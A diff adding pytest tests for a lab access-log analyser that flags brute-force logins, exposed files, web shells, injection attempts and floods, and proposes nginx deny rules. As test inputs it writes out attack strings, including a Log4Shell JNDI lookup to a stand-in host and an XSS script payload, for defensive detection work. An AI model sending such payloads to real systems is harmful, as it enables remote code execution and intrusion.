@@ -1,0 +1,111 @@
+import gzip
+import io
+import time
+
+import pytest
+from test_pcap_auto import client, send  # noqa: F401
+
+from lab import log_check
+from lab.log_check import analyze_log, as_text, sample_log
+
+
+def row(target="/", status=200, ip="203.0.113.7", second=0, method="GET", agent="Firefox"):
+    stamp = time.strftime("%d/Mar/2026:%H:%M:%S +0900", time.gmtime(second))
+    return f'{ip} - - [{stamp}] "{method} {target} HTTP/1.1" {status} 10 "-" "{agent}"'
+
+
+def report(*rows):
+    return analyze_log("\n".join(rows))
+
+
+def titles(*rows):
+    return {f.title: f for f in report(*rows).findings}
+
+
+def test_sample_tells_the_whole_story():
+    found = {f.title: f for f in analyze_log(sample_log()).findings}
+    assert found["숨겨야 할 파일이 열림"].where == "/.env"
+    brute = found["비밀번호 대입 공격"]
+    assert brute.verdict == "통했을 가능성 큼" and "302" in brute.evidence[0]
+    assert "500번대" in found["SQL 인젝션 시도"].why
+    assert found["XSS 시도"].actor == "203.0.113.50"  # 두 번 인코딩한 값
+    assert found["경로 조작 시도"].verdict == "막힌 것으로 보임"
+    assert {"숨은 페이지 찾기", "번호를 바꿔 가며 자료를 훑음", "공격 도구 사용", "비밀 값이 주소에 담겨 기록에 남음"} <= set(found)
+
+
+def test_ordinary_visits_are_quiet():
+    rows = [row(p, ip=f"198.51.100.{n % 5}", second=n * 3) for n, p in enumerate(
+        ["/", "/a.css", "/search?q=C%2B%2B+book", "/products?page=3", "/orders/1001", "/favicon.ico", "/login"] * 30)]
+    rows += [row("/login", 302, second=700 + n * 40, method="POST") for n in range(12)]
+    rows += [row(f"/list?page={n}", second=2000 + n) for n in range(40)]
+    assert report(*rows).findings == []
+
+
+def test_formats():
+    lines = ['127.0.0.1 - - [26/Dec/2026 00:40:04] "GET /a HTTP/1.1" 200 -',  # 이 실습 사이트가 남기는 모양
+             '2001:db8::1 - bob [26/Dec/2026:00:40:05 +0900] "GET /b HTTP/2.0" 200 5 "-" "say \\"hi\\""',
+             'my.site:443 203.0.113.9 - - [26/Dec/2026:00:40:06 +0900] "GET /c HTTP/1.1" 200 5']
+    r = report(*lines, "쓰레기", '999.1.1.1 - - [26/Dec/2026:00:40:06 +0900] "GET / HTTP/1.1" 200 5',
+               '1.1.1.1 - - [99/Dec/2026:00:40:06 +0900] "GET / HTTP/1.1" 200 5')
+    assert (r.total, r.skipped) == (3, 3)
+    assert {c[0] for c in r.clients} == {"127.0.0.1", "2001:db8::1", "203.0.113.9"}
+    for text in ("", "\n\n", "hello"):
+        with pytest.raises(ValueError):
+            analyze_log(text)
+
+
+def test_bruteforce_kinds():
+    tries = [row("/login", 401, second=n, method="POST") for n in range(12)]
+    assert titles(*tries)["비밀번호 대입 공격"].verdict == "응답만으로는 알 수 없음"
+    assert titles(*tries, row("/login", 429, second=13, method="POST"))["비밀번호 대입 공격"].verdict == "막힌 것으로 보임"
+    spread = [row("/login", 401, ip=f"203.0.113.{n % 10}", second=n, method="POST") for n in range(40)]
+    assert set(titles(*spread)) == {"여러 주소로 나눈 비밀번호 대입 의심"}
+
+
+def test_exposed_files_and_shell():
+    found = titles(row("/.git/config"), row("/uploads/a/cat.php", method="POST", second=1), row("/db.sql.gz", 404, second=2))
+    assert set(found) == {"숨겨야 할 파일이 열림", "올린 파일 폴더에서 스크립트가 실행됨", "숨은 파일을 찾아봄"}
+    assert not titles(row("/uploads/cat.png"), row("/docs/environment"), row("/.well-known/security.txt"))
+
+
+def test_log4shell_flood_and_secret():
+    assert "Log4Shell 시도" in titles(row(agent="${jndi:ldap://evil.example/a}"))
+    assert "요청을 한꺼번에 퍼부음" in titles(*[row(second=n // 60) for n in range(400)])
+    r = report(row("/reset?token=supersecretvalue"))
+    assert "supersecretvalue" not in as_text(r) and r.findings
+
+
+def test_block_rules_skip_myself():
+    attack = "/a?q=%3Cscript%3E"
+    assert report(row(attack, ip="127.0.0.1")).rules == []
+    rules = dict(report(row(attack)).rules)
+    assert rules["nginx (server 블록 안)"] == "deny 203.0.113.7;"
+
+
+def test_large_log_is_fast_enough():
+    text = "\n".join(row(f"/p/{n}?a={n}&b=hello+world", ip=f"10.0.{n % 200}.{n % 250}", second=n // 50) for n in range(20_000))
+    began = time.perf_counter()
+    assert analyze_log(text).total == 20_000
+    assert time.perf_counter() - began < 15
+
+
+def test_page(client):  # noqa: F811
+    page = send(client, "/logs/file", sample="1").text
+    assert "비밀번호 대입 공격" in page and "deny 203.0.113.7;" in page
+    packed = gzip.compress(sample_log().encode())
+    assert "숨겨야 할 파일이 열림" in send(client, "/logs/file", file=(io.BytesIO(packed), "access.log.gz")).text
+    page = send(client, "/logs/file", text=row("/a?q=%3Cscript%3Ealert(1)%3C/script%3E")).text
+    assert "XSS 시도" in page and "<script>alert" not in page
+    assert "읽을 수 있는 줄이 없습니다" in send(client, "/logs/file", text="hello").text
+    assert "압축을 풀지 못했습니다" in send(client, "/logs/file", file=(io.BytesIO(b"\x1f\x8bxx"), "a.gz")).text
+    assert "고르거나" in send(client, "/logs/file").text
+    assert "[높음]" in send(client, "/logs/file", sample="1", format="txt").text
+    assert analyze_log(client.get("/logs/sample-access.log").text).total > 100
+
+
+def test_command_line(tmp_path, capsys):
+    path = tmp_path / "access.log"
+    path.write_text(sample_log(), "utf-8")
+    assert log_check.main([str(path)]) == 0 and "비밀번호 대입 공격" in capsys.readouterr().out
+    assert log_check.main([str(path), "--out", str(tmp_path / "r.txt")]) == 0
+    assert log_check.main([str(tmp_path / "none")]) == 1
